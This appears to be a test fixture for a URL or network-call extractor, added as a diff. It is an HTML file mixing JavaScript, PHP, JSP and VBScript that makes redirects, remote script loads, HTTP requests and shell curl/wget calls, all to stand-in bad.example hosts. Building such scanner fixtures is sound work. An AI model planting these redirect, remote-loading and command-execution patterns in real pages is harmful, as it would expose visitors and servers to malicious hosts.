@@ -1,0 +1,34 @@
+<!DOCTYPE html>
+<html><head><title>extract-pack multi-stack IR sample</title>
+<script>
+// pack-oriented SEO / loader leftovers
+location.href = "https://pack-loc.bad.example/l";
+window.open("https://pack-open.bad.example/o");
+var cfg = {
+  "remote_feed": "https://pack-feed.bad.example/f.json",
+  "telemetry_url": "https://pack-tele.bad.example/t"
+};
+</script>
+</head>
+<body>
+<?php
+// sanitized IR dumps for extract-pack multi-stack-ir-peels
+@file_get_contents("php://filter/convert.base64-encode/resource=https://pack-filter.bad.example/f.php");
+wp_enqueue_script("x", "https://pack-enqueue.bad.example/e.js");
+$client->request("GET", "https://pack-guzzle.bad.example/g");
+file_get_html("https://pack-shd.bad.example/s.html");
+curl_setopt_array($ch, [CURLOPT_URL => "https://pack-curlarr.bad.example/c"]);
+?>
+<%
+Runtime.getRuntime().exec("curl https://pack-runtime.bad.example/r");
+new ProcessBuilder("wget", "https://pack-proc.bad.example/p").start();
+Jsoup.connect("https://pack-jsoup.bad.example/j").get();
+RestAssured.get("https://pack-restassured.bad.example/a");
+WebRequest.CreateHttp("https://pack-createhttp.bad.example/h");
+client.BaseAddress = new Uri("https://pack-baseaddr.bad.example/b");
+%>
+<script language="vbscript">
+Set http = CreateObject("WinHttp.WinHttpRequest.5.1")
+http.Open "GET", "https://pack-winhttp.bad.example/w", False
+</script>
+</body></html>
